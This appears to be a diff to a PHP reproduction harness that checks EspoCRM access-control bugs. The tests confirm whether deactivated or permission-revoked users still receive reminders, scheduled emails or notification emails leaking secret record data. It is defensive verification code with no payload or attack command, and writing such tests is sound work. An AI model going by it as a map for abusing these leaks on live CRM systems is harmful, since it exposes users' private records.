@@ -139,11 +139,13 @@ use Espo\Modules\Crm\Entities\Task;
 use Espo\Modules\Crm\Jobs\ProcessMassEmail;
 use Espo\Modules\Crm\Jobs\SendEmailReminders;
 use Espo\Modules\Crm\Jobs\SubmitPopupReminders;
+use Espo\Modules\Crm\Tools\Activities\PopupNotificationsProvider;
 use Espo\Modules\Crm\Tools\Activities\Upcoming\Params as UpcomingParams;
 use Espo\Modules\Crm\Tools\Activities\UpcomingService;
 use Espo\Modules\Crm\Tools\Lead\Convert\Params as LeadConvertParams;
 use Espo\Modules\Crm\Tools\Lead\Convert\Values as LeadConvertValues;
 use Espo\Modules\Crm\Tools\Lead\ConvertService as LeadConvertService;
+use Espo\Modules\Crm\Tools\MassEmail\QueueCreator as MassEmailQueueCreator;
 use Espo\Modules\Crm\Tools\Meeting\Service as MeetingService;
 use Espo\Modules\Crm\Tools\TargetList\OptOutService;
 use Espo\ORM\Query\Part\Condition;
@@ -315,6 +317,7 @@ const BUG_SOURCE_FILES = [
         . 'application/Espo/Repositories/User.php:108-117',
     BUG_15_ID => 'application/Espo/Core/Webhook/Queue.php:186-199',
     BUG_16_ID => 'application/Espo/Modules/Crm/Jobs/SubmitPopupReminders.php:89-165; '
+        . 'application/Espo/Modules/Crm/Tools/Activities/PopupNotificationsProvider.php:67-149; '
         . 'application/Espo/Modules/Crm/Jobs/SendEmailReminders.php:55-94; '
         . 'application/Espo/Modules/Crm/Tools/Reminder/Sender/EmailReminder.php:71-103',
     BUG_17_ID => 'application/Espo/Core/FieldProcessing/EmailAddress/Saver.php:426-569; '
@@ -351,7 +354,7 @@ const BUG_SOURCE_FILES = [
     BUG_30_ID => 'application/Espo/Tools/UserSecurity/Service.php:77-84,115-125,191-215,300-309; '
         . 'application/Espo/Core/Authentication/TwoFactor/Totp/TotpUserSetup.php:55-69,96-107',
     BUG_31_ID => 'application/Espo/Modules/Crm/Tools/Activities/UpcomingService.php:90-251',
-    BUG_32_ID => 'application/Espo/Core/Action/Actions/Merge/Merger.php:101-170,269-340,453-462',
+    BUG_32_ID => 'application/Espo/Core/Action/Actions/Merge/Merger.php:101-170,243-267,269-340,453-462',
     BUG_33_ID => 'application/Espo/Modules/Crm/Tools/Meeting/Service.php:210-255',
     BUG_34_ID => 'application/Espo/Core/Select/Text/Applier.php:71-103,173-188; '
         . 'application/Espo/Core/Select/Text/FullTextSearch/DefaultDataComposer.php:52-119; '
@@ -5444,6 +5447,7 @@ function runBug16RemindersDeactivatedAndRevokedAclLeak(
     ]);
 
     $receivedByUser = [];
+    $httpPopupReceivedByUser = [];
     $emailReceivedByAddress = [];
     try {
         // Channel 1: SubmitPopupReminders (WebSocket popup reminders).
@@ -5481,6 +5485,37 @@ function runBug16RemindersDeactivatedAndRevokedAclLeak(
             }
         }
 
+        // Channel 3: Default HTTP polling PopupNotificationsProvider::get($user) (used when useWebSocket=false).
+        // Seed a fresh set of Popup reminders right after Channel 1 so Channel 1 & Channel 3 never interfere.
+        foreach ([$authorizedUser->getId(), $revokedUser->getId(), $deactivatedUser->getId()] as $uid) {
+            $em->createEntity(Reminder::ENTITY_TYPE, [
+                'entityType' => Meeting::ENTITY_TYPE,
+                'entityId' => $meeting->getId(),
+                'type' => Reminder::TYPE_POPUP,
+                'userId' => $uid,
+                'startAt' => $startAt,
+                'remindAt' => $remindAt,
+                'isSubmitted' => false,
+            ]);
+        }
+        $httpPopupApp = new Application($applicationParams);
+        $httpPopupApp->setupSystemUser();
+        /** @var PopupNotificationsProvider $popupProvider */
+        $popupProvider = $httpPopupApp->getInjectableFactory()->create(PopupNotificationsProvider::class);
+        foreach ([$authorizedUser, $revokedUser, $deactivatedUser] as $targetUser) {
+            /** @var ?User $reloadedTarget */
+            $reloadedTarget = $em->getRDBRepositoryByClass(User::class)->getById($targetUser->getId());
+            if ($reloadedTarget === null) {
+                continue;
+            }
+            foreach ($popupProvider->get($reloadedTarget) as $item) {
+                $encodedItem = json_encode($item->getData(), JSON_THROW_ON_ERROR);
+                if (str_contains($encodedItem, $secretMeetingName)) {
+                    $httpPopupReceivedByUser[$reloadedTarget->getId()] = true;
+                }
+            }
+        }
+
         // Channel 2: SendEmailReminders -> EmailReminder -> real EmailSender -> real Sender -> TransportInterface capture.
         $smtpCapture = reproCreateSmtpCapture($applicationParams);
         $emailCronApp = new Application($smtpCapture['params']);
@@ -5510,15 +5545,21 @@ function runBug16RemindersDeactivatedAndRevokedAclLeak(
     $popupRevokedLeaked = isset($receivedByUser[$revokedUser->getId()]);
     $popupDeactivatedLeaked = isset($receivedByUser[$deactivatedUser->getId()]);
 
+    $httpPopupControlReceived = isset($httpPopupReceivedByUser[$authorizedUser->getId()]);
+    $httpPopupRevokedLeaked = isset($httpPopupReceivedByUser[$revokedUser->getId()]);
+    $httpPopupDeactivatedLeaked = isset($httpPopupReceivedByUser[$deactivatedUser->getId()]);
+
     $emailControlReceived = isset($emailReceivedByAddress[$authEmail]);
     $emailRevokedLeaked = isset($emailReceivedByAddress[$revokedEmail]);
     $emailDeactivatedLeaked = isset($emailReceivedByAddress[$deactivatedEmail]);
 
-    if (!$popupControlReceived || !$emailControlReceived || $revokedCanRead) {
+    if (!$popupControlReceived || !$httpPopupControlReceived || !$emailControlReceived || $revokedCanRead) {
         $status = 'ERROR';
     } elseif (
         $popupRevokedLeaked
         || $popupDeactivatedLeaked
+        || $httpPopupRevokedLeaked
+        || $httpPopupDeactivatedLeaked
         || $emailRevokedLeaked
         || $emailDeactivatedLeaked
     ) {
@@ -5530,16 +5571,19 @@ function runBug16RemindersDeactivatedAndRevokedAclLeak(
     return [
         'bugId' => BUG_16_ID,
         'status' => $status,
-        'expected' => 'Authorized active attendee receives BOTH popup and email reminders (positive controls), '
-            . 'while BOTH revoked-ACL (Meeting read=no) and deactivated (isActive=false) users are blocked on '
-            . 'BOTH SubmitPopupReminders and SendEmailReminders/EmailReminder.',
+        'expected' => 'Authorized active attendee receives WebSocket popup, HTTP PopupNotificationsProvider, and '
+            . 'email reminders (positive controls), while BOTH revoked-ACL (Meeting read=no) and deactivated '
+            . '(isActive=false) users are blocked across all 3 reminder channels.',
         'actual' => sprintf(
-            'revokedAclCanRead=%s; popup[control=%s, revokedLeak=%s, deactivatedLeak=%s]; '
-            . 'email[control=%s, revokedLeak=%s, deactivatedLeak=%s].',
+            'revokedAclCanRead=%s; wsPopup[ctrl=%s, rev=%s, deact=%s]; '
+            . 'httpPopup[ctrl=%s, rev=%s, deact=%s]; email[ctrl=%s, rev=%s, deact=%s].',
             $revokedCanRead ? 'true' : 'false',
             $popupControlReceived ? 'YES' : 'NO',
             $popupRevokedLeaked ? 'YES' : 'NO',
             $popupDeactivatedLeaked ? 'YES' : 'NO',
+            $httpPopupControlReceived ? 'YES' : 'NO',
+            $httpPopupRevokedLeaked ? 'YES' : 'NO',
+            $httpPopupDeactivatedLeaked ? 'YES' : 'NO',
             $emailControlReceived ? 'YES' : 'NO',
             $emailRevokedLeaked ? 'YES' : 'NO',
             $emailDeactivatedLeaked ? 'YES' : 'NO',
@@ -5550,6 +5594,9 @@ function runBug16RemindersDeactivatedAndRevokedAclLeak(
             'popupControlReceived' => $popupControlReceived,
             'popupRevokedLeaked' => $popupRevokedLeaked,
             'popupDeactivatedLeaked' => $popupDeactivatedLeaked,
+            'httpPopupControlReceived' => $httpPopupControlReceived,
+            'httpPopupRevokedLeaked' => $httpPopupRevokedLeaked,
+            'httpPopupDeactivatedLeaked' => $httpPopupDeactivatedLeaked,
             'emailControlReceived' => $emailControlReceived,
             'emailRevokedLeaked' => $emailRevokedLeaked,
             'emailDeactivatedLeaked' => $emailDeactivatedLeaked,
@@ -5632,13 +5679,36 @@ function runBug17EmailPhoneScalarWipeAndAclBypass(
     ], UpdateParams::create());
 
     $emailAfterA = $em->getSqlExecutor()
-        ->execute("SELECT opt_out, invalid FROM email_address WHERE lower = '{$sharedEmail}' AND deleted = 0")
+        ->execute("SELECT id, opt_out, invalid FROM email_address WHERE lower = '{$sharedEmail}' AND deleted = 0")
         ->fetch(\PDO::FETCH_ASSOC);
     $phoneAfterA = $em->getSqlExecutor()
-        ->execute("SELECT opt_out, invalid FROM phone_number WHERE name = '{$sharedPhone}' AND deleted = 0")
+        ->execute("SELECT id, opt_out, invalid FROM phone_number WHERE name = '{$sharedPhone}' AND deleted = 0")
         ->fetch(\PDO::FETCH_ASSOC);
 
-    $afterARowsExist = is_array($emailAfterA) && is_array($phoneAfterA);
+    $pdo17 = $em->getPDO();
+    $contactALinkedToSharedEmail = false;
+    $contactALinkedToSharedPhone = false;
+    if (is_array($emailAfterA) && isset($emailAfterA['id'])) {
+        $stE = $pdo17->prepare(
+            "SELECT COUNT(*) FROM entity_email_address WHERE entity_type = 'Contact' AND entity_id = ?"
+            . ' AND email_address_id = ? AND deleted = 0'
+        );
+        $stE->execute([$contactA->getId(), (string) $emailAfterA['id']]);
+        $contactALinkedToSharedEmail = (int) $stE->fetchColumn() === 1;
+    }
+    if (is_array($phoneAfterA) && isset($phoneAfterA['id'])) {
+        $stP = $pdo17->prepare(
+            "SELECT COUNT(*) FROM entity_phone_number WHERE entity_type = 'Contact' AND entity_id = ?"
+            . ' AND phone_number_id = ? AND deleted = 0'
+        );
+        $stP->execute([$contactA->getId(), (string) $phoneAfterA['id']]);
+        $contactALinkedToSharedPhone = (int) $stP->fetchColumn() === 1;
+    }
+
+    $afterARowsExist = is_array($emailAfterA)
+        && is_array($phoneAfterA)
+        && $contactALinkedToSharedEmail
+        && $contactALinkedToSharedPhone;
     $emailWiped = is_array($emailAfterA) && ((int) $emailAfterA['opt_out'] !== 1 || (int) $emailAfterA['invalid'] !== 1);
     $phoneWiped = is_array($phoneAfterA) && ((int) $phoneAfterA['opt_out'] !== 1 || (int) $phoneAfterA['invalid'] !== 1);
 
@@ -6520,6 +6590,21 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
         $revokedUser->set('emailAddress', 'bug21-revoked@example.com');
         $em->saveEntity($revokedUser);
 
+        $noCreateUser = reproCreateRegularUserWithRole(
+            $setupApp,
+            'repro_bug21_nocreate',
+            $password,
+            [
+                Email::ENTITY_TYPE => [
+                    Table::ACTION_CREATE => Table::LEVEL_YES,
+                    Table::ACTION_READ => Table::LEVEL_OWN,
+                    Table::ACTION_EDIT => Table::LEVEL_OWN,
+                ],
+            ],
+        );
+        $noCreateUser->set('emailAddress', 'bug21-nocreate@example.com');
+        $em->saveEntity($noCreateUser);
+
         $utc = new DateTimeZone('UTC');
         $futureSendAt = (new DateTimeImmutable('+10 minutes', $utc))->format('Y-m-d H:i:s');
         $pastSendAt = (new DateTimeImmutable('-2 minutes', $utc))->format('Y-m-d H:i:s');
@@ -6565,7 +6650,18 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
             'bug21-rcpt-revoked@example.com',
             'BUG21_REVOKED_USER_DRAFT',
         );
-        $emailIds = [$activeDraft->getId(), $deactivatedDraft->getId(), $revokedDraft->getId()];
+        $noCreateDraft = $createDraft(
+            'repro_bug21_nocreate',
+            'bug21-nocreate@example.com',
+            'bug21-rcpt-nocreate@example.com',
+            'BUG21_NOCREATE_USER_DRAFT',
+        );
+        $emailIds = [
+            $activeDraft->getId(),
+            $deactivatedDraft->getId(),
+            $revokedDraft->getId(),
+            $noCreateDraft->getId(),
+        ];
 
         // Backdate send_at in DB without touching modified_by_id.
         $quotedIds = implode("','", $emailIds);
@@ -6573,7 +6669,8 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
             "UPDATE email SET send_at = '{$pastSendAt}' WHERE id IN ('{$quotedIds}')"
         );
 
-        // Deactivate user 2 & revoke user 3's Email read/edit (keeping create=yes).
+        // Deactivate user 2, revoke user 3's Email read/edit (keeping create=yes),
+        // and decouple user 4 by revoking ONLY Email create=no (keeping read=own, edit=own).
         $deactivatedUser->set(User::FIELD_IS_ACTIVE, false);
         $em->saveEntity($deactivatedUser);
         $setupApp->getInjectableFactory()->create(AclCacheClearer::class)->clearForUser($deactivatedUser);
@@ -6585,12 +6682,23 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
                 Table::ACTION_EDIT => Table::LEVEL_NO,
             ],
         ]);
+        reproUpdateUserRoleData($setupApp, $noCreateUser, 'repro_bug21_nocreate', [
+            Email::ENTITY_TYPE => [
+                Table::ACTION_CREATE => Table::LEVEL_NO,
+                Table::ACTION_READ => Table::LEVEL_OWN,
+                Table::ACTION_EDIT => Table::LEVEL_OWN,
+            ],
+        ]);
 
         /** @var AclManager $aclManager */
         $aclManager = $setupApp->getContainer()->getByClass(AclManager::class);
         /** @var User $revokedUserFetched */
         $revokedUserFetched = $em->getRDBRepositoryByClass(User::class)->getById($revokedUser->getId());
         $revokedCanRead = $aclManager->checkEntityRead($revokedUserFetched, $revokedDraft);
+        /** @var User $noCreateUserFetched */
+        $noCreateUserFetched = $em->getRDBRepositoryByClass(User::class)->getById($noCreateUser->getId());
+        $noCreateCanRead = $aclManager->checkEntityRead($noCreateUserFetched, $noCreateDraft);
+        $noCreateCanCreate = $aclManager->checkScope($noCreateUserFetched, Email::ENTITY_TYPE, Table::ACTION_CREATE);
 
         $capture = reproCreateSmtpCapture($applicationParams);
         $cronApp = new Application($capture['params']);
@@ -6604,6 +6712,7 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
         $activeDelivered = false;
         $deactivatedDelivered = false;
         $revokedDelivered = false;
+        $noCreateDelivered = false;
         foreach ($deliveries as $mail) {
             if (
                 in_array('bug21-rcpt-active@example.com', $mail['to'], true)
@@ -6623,6 +6732,12 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
             ) {
                 $revokedDelivered = true;
             }
+            if (
+                in_array('bug21-rcpt-nocreate@example.com', $mail['to'], true)
+                && str_contains($mail['subject'], 'BUG21_NOCREATE_USER_DRAFT')
+            ) {
+                $noCreateDelivered = true;
+            }
         }
 
         $fetchRow = static function (string $id) use ($em): array|false {
@@ -6637,12 +6752,17 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
         $activeRow = $fetchRow($activeDraft->getId());
         $deactivatedRow = $fetchRow($deactivatedDraft->getId());
         $revokedRow = $fetchRow($revokedDraft->getId());
-        $rowsExist = is_array($activeRow) && is_array($deactivatedRow) && is_array($revokedRow);
+        $noCreateRow = $fetchRow($noCreateDraft->getId());
+        $rowsExist = is_array($activeRow)
+            && is_array($deactivatedRow)
+            && is_array($revokedRow)
+            && is_array($noCreateRow);
 
         $activeStatus = is_array($activeRow) ? (string) ($activeRow['status'] ?? '') : '';
         $activeModifiedBy = is_array($activeRow) ? (string) ($activeRow['modified_by_id'] ?? '') : '';
         $deactivatedStatus = is_array($deactivatedRow) ? (string) ($deactivatedRow['status'] ?? '') : '';
         $revokedStatus = is_array($revokedRow) ? (string) ($revokedRow['status'] ?? '') : '';
+        $noCreateStatus = is_array($noCreateRow) ? (string) ($noCreateRow['status'] ?? '') : '';
     } finally {
         if ($emailIds !== []) {
             $quoted = implode("','", $emailIds);
@@ -6653,13 +6773,21 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
         $restoreSmtp();
     }
 
-    if (!$rowsExist || !$activeDelivered || $activeStatus !== Email::STATUS_SENT || $revokedCanRead) {
+    if (
+        !$rowsExist
+        || !$activeDelivered
+        || $activeStatus !== Email::STATUS_SENT
+        || $revokedCanRead
+        || !$noCreateCanRead
+        || $noCreateCanCreate
+    ) {
         $status = 'ERROR';
-    } elseif ($deactivatedDelivered || $revokedDelivered || $activeModifiedBy === 'system') {
+    } elseif ($deactivatedDelivered || $revokedDelivered || $noCreateDelivered || $activeModifiedBy === 'system') {
         $status = 'REPRODUCED';
     } elseif (
         $deactivatedStatus !== Email::STATUS_SENT
         && $revokedStatus !== Email::STATUS_SENT
+        && $noCreateStatus !== Email::STATUS_SENT
         && $activeModifiedBy === $activeUser->getId()
     ) {
         $status = 'FIXED';
@@ -6671,10 +6799,12 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
         'bugId' => BUG_21_ID,
         'status' => $status,
         'expected' => 'Active user scheduled draft is sent with modified_by_id=userId (positive control), '
-            . 'while deactivated and revoked-read users scheduled drafts are NOT sent.',
+            . 'while deactivated, revoked-read (create=yes,read=no), and revoked-create (create=no,read=own) '
+            . 'users scheduled drafts are NOT sent.',
         'actual' => sprintf(
             'activeControl(delivered=%s, status=%s, modifiedBy=%s); deactivated(delivered=%s, status=%s); '
-            . 'revoked(canRead=%s, delivered=%s, status=%s).',
+            . 'revokedRead(canRead=%s, delivered=%s, status=%s); '
+            . 'revokedCreate(canCreate=%s, canRead=%s, delivered=%s, status=%s).',
             $activeDelivered ? 'YES' : 'NO',
             $activeStatus,
             $activeModifiedBy,
@@ -6683,6 +6813,10 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
             $revokedCanRead ? 'true' : 'false',
             $revokedDelivered ? 'YES' : 'NO',
             $revokedStatus,
+            $noCreateCanCreate ? 'true' : 'false',
+            $noCreateCanRead ? 'true' : 'false',
+            $noCreateDelivered ? 'YES' : 'NO',
+            $noCreateStatus,
         ),
         'evidence' => [
             'activeUserId' => $activeUser->getId(),
@@ -6694,6 +6828,10 @@ function runBug21ScheduledEmailsDeactivatedAndSystemModifier(
             'revokedCanRead' => $revokedCanRead,
             'revokedDelivered' => $revokedDelivered,
             'revokedStatus' => $revokedStatus,
+            'noCreateCanCreate' => $noCreateCanCreate,
+            'noCreateCanRead' => $noCreateCanRead,
+            'noCreateDelivered' => $noCreateDelivered,
+            'noCreateStatus' => $noCreateStatus,
         ],
         'sourceFile' => $sourceFile,
     ];
@@ -6721,13 +6859,19 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
         'mentionEmailNotifications' => true,
         'streamEmailNotifications' => true,
         'streamEmailNotificationsEntityList' => [CaseObj::ENTITY_TYPE],
-        'streamEmailNotificationsTypeList' => [Note::TYPE_POST],
+        'streamEmailNotificationsTypeList' => [
+            Note::TYPE_POST,
+            Note::TYPE_STATUS,
+            Note::TYPE_EMAIL_RECEIVED,
+        ],
     ]);
 
     $notifIds = [];
     try {
         $authEmail = 'bug22-auth@example.com';
         $revokedEmail = 'bug22-revoked@example.com';
+        $streamNoEmail = 'bug22-streamno@example.com';
+        $noEmailPermEmail = 'bug22-noemailperm@example.com';
         $deactivatedEmail = 'bug22-inactive@example.com';
 
         $createNotifUser = static function (string $userName, string $emailAddr) use ($setupApp, $em, $password): User {
@@ -6735,6 +6879,9 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
                 CaseObj::ENTITY_TYPE => [
                     Table::ACTION_READ => Table::LEVEL_ALL,
                     Table::ACTION_STREAM => Table::LEVEL_ALL,
+                ],
+                Email::ENTITY_TYPE => [
+                    Table::ACTION_READ => Table::LEVEL_ALL,
                 ],
             ]);
             $u->set('emailAddress', $emailAddr);
@@ -6753,6 +6900,8 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
 
         $authUser = $createNotifUser('repro_bug22_auth', $authEmail);
         $revokedUser = $createNotifUser('repro_bug22_revoked', $revokedEmail);
+        $streamNoUser = $createNotifUser('repro_bug22_streamno', $streamNoEmail);
+        $noEmailPermUser = $createNotifUser('repro_bug22_noemailperm', $noEmailPermEmail);
         $deactivatedUser = $createNotifUser('repro_bug22_inactive', $deactivatedEmail);
 
         $secretCaseTitle = 'BUG22_SECRET_CASE_TITLE';
@@ -6762,7 +6911,13 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
 
         /** @var StreamService $streamService */
         $streamService = $setupApp->getInjectableFactory()->create(StreamService::class);
-        foreach ([$authUser->getId(), $revokedUser->getId(), $deactivatedUser->getId()] as $uid) {
+        foreach ([
+            $authUser->getId(),
+            $revokedUser->getId(),
+            $streamNoUser->getId(),
+            $noEmailPermUser->getId(),
+            $deactivatedUser->getId(),
+        ] as $uid) {
             $streamService->followEntity($case, $uid, false);
         }
 
@@ -6784,22 +6939,85 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
             'type' => Note::TYPE_POST,
             'parentType' => CaseObj::ENTITY_TYPE,
             'parentId' => $case->getId(),
-            'post' => $mentionToken . ' @repro_bug22_auth @repro_bug22_revoked @repro_bug22_inactive',
+            'post' => $mentionToken . ' @repro_bug22_auth @repro_bug22_revoked @repro_bug22_streamno @repro_bug22_inactive',
         ], CreateParams::create())->getEntity();
+
+        $statusNote = $em->createEntity(Note::ENTITY_TYPE, [
+            'type' => Note::TYPE_UPDATE,
+            'parentType' => CaseObj::ENTITY_TYPE,
+            'parentId' => $case->getId(),
+            'data' => (object) [
+                'field' => 'status',
+                'value' => 'Assigned',
+            ],
+        ]);
+
+        $emailRecSubjectToken = 'BUG22_SECRET_INBOUND_SUBJECT';
+        $emailRecBodyToken = 'BUG22_SECRET_INBOUND_BODY';
+        $inboundEmail = $em->createEntity(Email::ENTITY_TYPE, [
+            'name' => $emailRecSubjectToken,
+            'status' => Email::STATUS_ARCHIVED,
+            'isHtml' => false,
+            'body' => $emailRecBodyToken,
+            'bodyPlain' => $emailRecBodyToken,
+            'from' => 'outside-client@example.test',
+            'to' => 'support-desk@example.test',
+            'parentType' => CaseObj::ENTITY_TYPE,
+            'parentId' => $case->getId(),
+        ]);
+        $emailRecNote = $em->createEntity(Note::ENTITY_TYPE, [
+            'type' => Note::TYPE_EMAIL_RECEIVED,
+            'parentType' => CaseObj::ENTITY_TYPE,
+            'parentId' => $case->getId(),
+            'relatedType' => Email::ENTITY_TYPE,
+            'relatedId' => $inboundEmail->getId(),
+            'post' => $emailRecBodyToken,
+            'data' => (object) [
+                'emailId' => $inboundEmail->getId(),
+                'emailName' => $emailRecSubjectToken,
+                'fromString' => 'outside-client@example.test',
+            ],
+        ]);
+
+        $trackedUserIds = [
+            $authUser->getId(),
+            $revokedUser->getId(),
+            $streamNoUser->getId(),
+            $noEmailPermUser->getId(),
+            $deactivatedUser->getId(),
+        ];
+        $quotedTracked = implode("','", $trackedUserIds);
 
         $postNotifRows = $em->getSqlExecutor()
             ->execute(
-                "SELECT id FROM notification WHERE type = 'Note' AND related_id = '{$postNote->getId()}' AND deleted = 0"
+                "SELECT id FROM notification WHERE type = 'Note' AND related_id = '{$postNote->getId()}' "
+                . "AND user_id IN ('{$quotedTracked}') AND deleted = 0"
             )
             ->fetchAll(\PDO::FETCH_COLUMN);
         $mentionNotifRows = $em->getSqlExecutor()
             ->execute(
-                "SELECT id FROM notification WHERE type = 'MentionInPost' AND related_id = '{$mentionNote->getId()}' AND deleted = 0"
+                "SELECT id FROM notification WHERE type = 'MentionInPost' AND related_id = '{$mentionNote->getId()}' "
+                . "AND user_id IN ('{$quotedTracked}') AND deleted = 0"
+            )
+            ->fetchAll(\PDO::FETCH_COLUMN);
+        $statusNotifRows = $em->getSqlExecutor()
+            ->execute(
+                "SELECT id FROM notification WHERE type = 'Note' AND related_id = '{$statusNote->getId()}' "
+                . "AND user_id IN ('{$quotedTracked}') AND deleted = 0"
+            )
+            ->fetchAll(\PDO::FETCH_COLUMN);
+        $emailRecNotifRows = $em->getSqlExecutor()
+            ->execute(
+                "SELECT id FROM notification WHERE type = 'Note' AND related_id = '{$emailRecNote->getId()}' "
+                . "AND user_id IN ('{$quotedTracked}') AND deleted = 0"
             )
             ->fetchAll(\PDO::FETCH_COLUMN);
 
-        $setupNotifsValid = count($postNotifRows) === 3 && count($mentionNotifRows) === 3;
-        foreach (array_merge($postNotifRows, $mentionNotifRows) as $nid) {
+        $setupNotifsValid = count($postNotifRows) === 5
+            && count($mentionNotifRows) === 4
+            && count($statusNotifRows) === 5
+            && count($emailRecNotifRows) === 5;
+        foreach (array_merge($postNotifRows, $mentionNotifRows, $statusNotifRows, $emailRecNotifRows) as $nid) {
             $notifIds[] = (string) $nid;
         }
 
@@ -6812,7 +7030,8 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
             );
         }
 
-        // Deactivate user 3 and revoke user 2's Case read/stream ACL before cron runs.
+        // Deactivate user 5, revoke user 2's Case read+stream, revoke ONLY Case stream on user 3 (read=all, stream=no),
+        // and revoke ONLY Email read on user 4 (Case read=all, stream=all, Email read=no).
         $deactivatedUser->set(User::FIELD_IS_ACTIVE, false);
         $em->saveEntity($deactivatedUser);
         $setupApp->getInjectableFactory()->create(AclCacheClearer::class)->clearForUser($deactivatedUser);
@@ -6822,6 +7041,27 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
                 Table::ACTION_READ => Table::LEVEL_NO,
                 Table::ACTION_STREAM => Table::LEVEL_NO,
             ],
+            Email::ENTITY_TYPE => [
+                Table::ACTION_READ => Table::LEVEL_ALL,
+            ],
+        ]);
+        reproUpdateUserRoleData($setupApp, $streamNoUser, 'repro_bug22_streamno', [
+            CaseObj::ENTITY_TYPE => [
+                Table::ACTION_READ => Table::LEVEL_ALL,
+                Table::ACTION_STREAM => Table::LEVEL_NO,
+            ],
+            Email::ENTITY_TYPE => [
+                Table::ACTION_READ => Table::LEVEL_ALL,
+            ],
+        ]);
+        reproUpdateUserRoleData($setupApp, $noEmailPermUser, 'repro_bug22_noemailperm', [
+            CaseObj::ENTITY_TYPE => [
+                Table::ACTION_READ => Table::LEVEL_ALL,
+                Table::ACTION_STREAM => Table::LEVEL_ALL,
+            ],
+            Email::ENTITY_TYPE => [
+                Table::ACTION_READ => Table::LEVEL_NO,
+            ],
         ]);
 
         /** @var AclManager $aclManager */
@@ -6829,6 +7069,13 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
         /** @var User $revokedUserFetched */
         $revokedUserFetched = $em->getRDBRepositoryByClass(User::class)->getById($revokedUser->getId());
         $revokedCanRead = $aclManager->checkEntityRead($revokedUserFetched, $case);
+        /** @var User $streamNoUserFetched */
+        $streamNoUserFetched = $em->getRDBRepositoryByClass(User::class)->getById($streamNoUser->getId());
+        $streamNoCanRead = $aclManager->checkEntityRead($streamNoUserFetched, $case);
+        $streamNoCanStream = $aclManager->checkEntityStream($streamNoUserFetched, $case);
+        /** @var User $noEmailPermFetched */
+        $noEmailPermFetched = $em->getRDBRepositoryByClass(User::class)->getById($noEmailPermUser->getId());
+        $noEmailPermCanReadEmail = $aclManager->checkEntityRead($noEmailPermFetched, $inboundEmail);
 
         $capture = reproCreateSmtpCapture($applicationParams);
         $cronApp = new Application($capture['params']);
@@ -6855,13 +7102,45 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
 
             return false;
         };
+        $hasStatusDelivery = static function (string $emailAddr) use ($deliveries, $secretCaseTitle): bool {
+            foreach ($deliveries as $mail) {
+                if (!in_array($emailAddr, $mail['to'], true)) {
+                    continue;
+                }
+                $haystack = $mail['subject'] . "\n" . $mail['htmlBody'] . "\n" . $mail['textBody'];
+                if (str_contains($haystack, $secretCaseTitle) && str_contains($haystack, 'Assigned')) {
+                    return true;
+                }
+            }
+
+            return false;
+        };
 
         $postAuthReceived = $hasDelivery($authEmail, $postToken);
         $postRevokedLeaked = $hasDelivery($revokedEmail, $postToken);
+        $postStreamNoLeaked = $hasDelivery($streamNoEmail, $postToken);
         $postDeactivatedLeaked = $hasDelivery($deactivatedEmail, $postToken);
+
         $mentionAuthReceived = $hasDelivery($authEmail, $mentionToken);
         $mentionRevokedLeaked = $hasDelivery($revokedEmail, $mentionToken);
+        $mentionStreamNoLeaked = $hasDelivery($streamNoEmail, $mentionToken);
         $mentionDeactivatedLeaked = $hasDelivery($deactivatedEmail, $mentionToken);
+
+        $statusAuthReceived = $hasStatusDelivery($authEmail);
+        $statusRevokedLeaked = $hasStatusDelivery($revokedEmail);
+        $statusStreamNoLeaked = $hasStatusDelivery($streamNoEmail);
+        $statusDeactivatedLeaked = $hasStatusDelivery($deactivatedEmail);
+
+        $emailRecAuthReceived = $hasDelivery($authEmail, $emailRecSubjectToken)
+            || $hasDelivery($authEmail, $emailRecBodyToken);
+        $emailRecRevokedLeaked = $hasDelivery($revokedEmail, $emailRecSubjectToken)
+            || $hasDelivery($revokedEmail, $emailRecBodyToken);
+        $emailRecStreamNoLeaked = $hasDelivery($streamNoEmail, $emailRecSubjectToken)
+            || $hasDelivery($streamNoEmail, $emailRecBodyToken);
+        $emailRecNoEmailPermLeaked = $hasDelivery($noEmailPermEmail, $emailRecSubjectToken)
+            || $hasDelivery($noEmailPermEmail, $emailRecBodyToken);
+        $emailRecDeactivatedLeaked = $hasDelivery($deactivatedEmail, $emailRecSubjectToken)
+            || $hasDelivery($deactivatedEmail, $emailRecBodyToken);
     } finally {
         if ($notifIds !== []) {
             $quotedNotifs = implode("','", $notifIds);
@@ -6872,13 +7151,34 @@ function runBug22EmailNotificationsDeactivatedAndRevokedAclLeak(
         $restoreSmtp();
     }
 
-    if (!$setupNotifsValid || !$postAuthReceived || !$mentionAuthReceived || $revokedCanRead) {
+    $aclSanityOk = !$revokedCanRead
+        && $streamNoCanRead
+        && !$streamNoCanStream
+        && !$noEmailPermCanReadEmail;
+
+    if (
+        !$setupNotifsValid
+        || !$aclSanityOk
+        || !$postAuthReceived
+        || !$mentionAuthReceived
+        || !$statusAuthReceived
+        || !$emailRecAuthReceived
+    ) {
         $status = 'ERROR';
     } elseif (
         $postRevokedLeaked
+        || $postStreamNoLeaked
         || $postDeactivatedLeaked
         || $mentionRevokedLeaked
+        || $mentionStreamNoLeaked
         || $mentionDeactivatedLeaked
+        || $statusRevokedLeaked
+        || $statusStreamNoLeaked
+        || $statusDeactivatedLeaked
+        || $emailRecRevokedLeaked
+        || $emailRecStreamNoLeaked
+        || $emailRecNoEmailPermLeaked
+        || $emailRecDeactivatedLeaked
     ) {
         $status = 'REPRODUCED';
     } else {
